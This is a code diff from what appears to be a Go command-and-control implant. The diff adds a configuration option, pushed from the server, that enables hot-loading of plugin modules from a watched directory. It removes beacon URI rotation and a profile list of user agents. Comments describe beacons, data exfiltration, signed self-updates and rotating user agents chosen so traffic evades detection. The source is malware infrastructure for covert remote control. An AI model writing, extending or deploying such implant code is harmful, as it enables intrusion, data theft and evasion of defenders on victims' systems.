@@ -9,7 +9,6 @@ import (
 	"strconv"
 	"strings"
 	"sync"
-	"sync/atomic"
 	"time"
 )
 
@@ -29,6 +28,9 @@ type ConfigOverride struct {
 	// Delivered over the encrypted session and persisted locally; without it
 	// the agent refuses self_update entirely.
 	UpdatePubKey string `json:"update_pub_key,omitempty"`
+	// ModuleHostWatchDir enables the plugin_host directory hot-loader when
+	// non-empty (relative paths resolve against the agent executable directory).
+	ModuleHostWatchDir string `json:"module_host_watch_dir,omitempty"`
 }
 
 var configOverrides struct {
@@ -103,6 +105,12 @@ func handleConfigPush(task Task, res *TaskResult) {
 		updatePinnedPubKeyHex = key
 		persistUpdatePubKey(key)
 	}
+	if cfg.ModuleHostWatchDir != "" {
+		if !setModuleHostWatchDir(cfg.ModuleHostWatchDir) {
+			res.Error = "config_push: invalid module_host_watch_dir (single-line path, at most 260 bytes)"
+			return
+		}
+	}
 	// Re-derive the typed globals (Interval/Jitter/etc.) from the canonical
 	// string config so the overrides take effect and survive a later reparse.
 	reparseNetworkConfig()
@@ -136,10 +144,10 @@ var defaultUserAgentPool = []string{
 	"Mozilla/5.0 (iPhone; CPU iPhone OS 18_5 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/18.5 Mobile/22F76 Safari/604.1",
 }
 
-// randomUserAgent returns a UA drawn from the v2 profile pool (if set), the
-// configured UA, plus the built-in pool. Called on every outbound request so
-// no two beacons/exfils share a static UA. Uses the crypto-seeded global rng
-// (plain math/rand defaults to seed 1 and would repeat every restart).
+// randomUserAgent returns a UA drawn from the configured UA plus the built-in
+// pool. Called on every outbound request so no two beacons/exfils share a
+// static UA. Uses the crypto-seeded global rng (plain math/rand defaults to
+// seed 1 and would repeat every restart).
 func randomUserAgent() string {
 	configOverrides.RLock()
 	base := UserAgent
@@ -148,11 +156,6 @@ func randomUserAgent() string {
 	}
 	configOverrides.RUnlock()
 	pool := []string{base}
-	for _, line := range strings.Split(UserAgentsStr, "\n") {
-		if ua := strings.TrimSpace(line); ua != "" {
-			pool = append(pool, ua)
-		}
-	}
 	pool = append(pool, defaultUserAgentPool...)
 	return pool[rng.Intn(len(pool))]
 }
@@ -187,32 +190,6 @@ func getActiveHeaders() map[string]string {
 	return nil
 }
 
-var beaconURICounter atomic.Uint64
-
-// parseBeaconURIList splits the comma-joined v2 rotation list, dropping
-// blanks. Order is preserved: index 0 is the primary URI.
-func parseBeaconURIList(joined string) []string {
-	var out []string
-	for _, part := range strings.Split(joined, ",") {
-		if u := strings.TrimSpace(part); u != "" {
-			out = append(out, u)
-		}
-	}
-	return out
-}
-
-// rotatedBeaconURI picks the next URI from the v2 rotation list in strict
-// round-robin order so consecutive beacons spread across all profile URIs.
-// A single-entry (or empty) list returns uri unchanged.
-func rotatedBeaconURI(uri, joined string) string {
-	list := parseBeaconURIList(joined)
-	if len(list) <= 1 {
-		return uri
-	}
-	n := beaconURICounter.Add(1) - 1
-	return list[int(n%uint64(len(list)))]
-}
-
 func getActiveBeaconURIFromConfig() string {
 	configOverrides.RLock()
 	uri := configOverrides.beaconURI
@@ -220,13 +197,7 @@ func getActiveBeaconURIFromConfig() string {
 	if uri != "" {
 		return uri
 	}
-	base := getActiveBeaconURI()
-	if BeaconURIsStr != "" {
-		if rotated := rotatedBeaconURI(base, BeaconURIsStr); rotated != "" {
-			return rotated
-		}
-	}
-	return base
+	return getActiveBeaconURI()
 }
 
 // beaconWSURI returns the WebSocket beacon path for the configured URI. The
